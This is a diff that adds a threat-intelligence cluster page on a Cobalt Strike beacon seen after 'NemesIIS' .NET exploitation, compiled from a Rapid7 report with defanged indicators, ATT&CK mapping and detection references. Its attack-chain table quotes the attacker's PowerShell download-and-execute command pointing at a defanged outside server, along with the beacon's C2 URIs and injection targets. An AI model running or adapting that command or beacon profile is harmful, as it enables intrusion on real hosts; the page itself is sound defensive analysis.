@@ -1,0 +1,82 @@
+# C-09: Cobalt Strike beacon from 38.33.137[.]165 (Swagger profile)
+
+**Cluster confidence:** medium · **CVE:** CVE-2026-142748 · **Last updated:** 2026-12-14
+
+## Bottom line
+
+We assess that the Cobalt Strike deployments Rapid7 saw after NemesIIS exploitation are probably (likely, 55–80%) one delivery chain run from one server. In "some environments", Rapid7 saw PowerShell download a script from hxxp://38.33.137[.]165:30858/Wmdrb. The script is an obfuscated loader whose second stage injects a Cobalt Strike 4.4 beacon that calls back to the same address on port 21053, using `/Swagger/...` URIs. Rapid7 names no actor.
+
+The medium grade covers the PowerShell downloads from 38.33.137[.]165 and the beacon they install. One infrastructure overlap ties them: the same payload and C2 server. That overlap rests on our reading that Rapid7's single sample command and single beacon configuration stand for every environment it mentions; Rapid7 gives no count and no times. One operator is not shown.
+
+- **Evidence base:** probably 2 or more independent observations, all from Rapid7's telemetry of impacted customers ("some environments"; Rapid7 gives no count). Rapid7 acquired and analysed one loader, one second stage and one beacon configuration, which count as one observation.
+- **Defined by:** shared infrastructure
+- **Main alternative:** each environment had a different server, and Rapid7 published one example. The cluster would then be one intrusion, not a delivery chain across environments. Cobalt Strike is also widely used, often in cracked copies: a match on the tool or its general behaviour says nothing about who ran it.
+
+## Vendor names
+
+_How each source names this activity._
+
+| Source | Name or label used | Link |
+| --- | --- | --- |
+| Rapid7 | "Cobalt Strike deployment" by "the threat actor" | [Rapid7, Rapid7 observed exploitation and Indicators of compromise](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/) |
+
+## Timeline (UTC)
+
+_Dated events in time order._
+
+| Time (UTC) | Event | Source | Observation |
+| --- | --- | --- | --- |
+| by 2026-12-09T20:22Z | Rapid7 adds its observed exploitation and IOC sections, including the Cobalt Strike deployment (update dated 2026-12-09; the page metadata records a change at 20:22Z, and the archived copy of 2026-12-10T03:22Z shows the sections). Times of the deployments themselves are not reported | Rapid7 | ✔ observed (customer telemetry) |
+
+## Attack chain
+
+_One row per step; legend: ✔ observed · ~ inferred · ↪ relayed · blank = not reported_
+
+| Step | ATT&CK | Rapid7 |
+| --- | --- | --- |
+| NemesIIS exploitation, then enumeration commands (Rapid7 saw these at all impacted customers; it does not say whether they preceded each Cobalt Strike deployment) | T1190 Exploit Public-Facing Application; T1033 System Owner/User Discovery | ✔ |
+| PowerShell `(IEX ((new-object net.webclient).downloadstring('hxxp://38.33.137[.]165:30858/Wmdrb'))` | T1059.001 PowerShell; T1105 Ingress Tool Transfer | ✔ |
+| `Wmdrb`, an obfuscated loader, runs a second-stage PowerShell script in memory | T1027 Obfuscated Files or Information; T1620 Reflective Code Loading | ✔ (sample analysis) |
+| The second stage, a shellcode runner, injects a Cobalt Strike beacon into a spawned `%windir%\sysnative\werfault.exe` (x64) or `%windir%\syswow64\svchost.exe -k wksvc` (x86) | T1055 Process Injection | ✔ (sample analysis) |
+| Beacon over HTTP to 38.33.137[.]165:21053, GET `/Swagger/Display/ver2/v9.26/cloud/2A8GE` and POST `/Swagger/Define/ver2/v4.01/cloud/XLNZ7`, user agent of Firefox 3.6 | T1071.001 Web Protocols | ✔ (sample analysis) |
+
+## Infrastructure
+
+_Defanged indicators only._
+
+| Indicator (defanged) | Role | Hosting | First–last seen | Sources |
+| --- | --- | --- | --- | --- |
+| 38.33.137[.]165 | payload_host; c2 | not stated | not reported (first reported 2026-12-09) | Rapid7 |
+| hxxp://38.33.137[.]165:30858/Wmdrb | download_url | same host | not reported | Rapid7 |
+| 38.33.137[.]165:21053 | c2 (beacon) | same host | not reported | Rapid7 |
+
+## Indicators and detections
+
+- [indicators.md](../indicators.md): 38.33.137[.]165, its port 21053, the `Wmdrb` URL and its three hashes, the two `/Swagger/` URIs, the cookie name and the POST parameter are C-09 medium. The beacon's user agent, its license ID (watermark) `987654321` and its two spawn-to processes are generic (low, not to block) and untagged.
+- [detections.md](../detections.md): [D-23](../detections.md#d-23-cobalt-strike-beacon-with-swagger-uris-to-38331371165) (the beacon's network profile), [D-02](../detections.md#d-02-iis-worker-starts-compiler-pairs-exploit-checks-and-discovery-commands) (PowerShell `Net.WebClient` `DownloadString` with `IEX` under `w3wp.exe`).
+
+## Discrepancies and variants
+
+_Where sources disagree or differ._
+
+| Topic | Source | Says | CONFLICT or VARIANT |
+| --- | --- | --- | --- |
+| C2 address spelling | Rapid7 | The prose writes `38[.]33[.1]37[.]165`, a garbled defang; the IOC list and the configuration give 38.33.137[.]165 | Neither: a typo within one report, our reading |
+| Spawn-to labels | Rapid7 | The prose labels the x64 entry `pawnto_x64` and doubles the backslashes; the configuration gives `SpawnTo (x64)` with single backslashes | Neither: a typo within one report |
+
+## Possibly related
+
+_Low-confidence links that do not make the activity a member._
+
+None. Field Effect (Update 3, 2026-12-09T23:40Z) relays unnamed vendors on Cobalt Strike "on some compromised servers", with no host, hash or configuration, so nothing ties it to this server (unclustered, in [clusters/README.md](README.md)). It came about 3 hours 20 minutes after Rapid7's Cobalt Strike section went up (by 20:22Z), so it may be relaying Rapid7 (our reading): never count it as independent corroboration of this cluster.
+
+## Open questions and intelligence gaps
+
+- **Scale and timing:** how many environments, and when; Rapid7 gives neither.
+- **Exploit source:** which of Rapid7's 20 listed source addresses, if any, preceded the PowerShell download; Rapid7 does not tie them together.
+- **Second stage:** Rapid7 publishes no hash of the second-stage shellcode runner or of the beacon.
+- **Follow-on activity:** Rapid7 reports nothing done through the beacon.
+
+## Sources
+
+- [Rapid7: NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/), Rapid7 observed exploitation (Cobalt Strike deployment) and Indicators of compromise (Cobalt Strike config, File hashes), added in the update of 2026-12-09
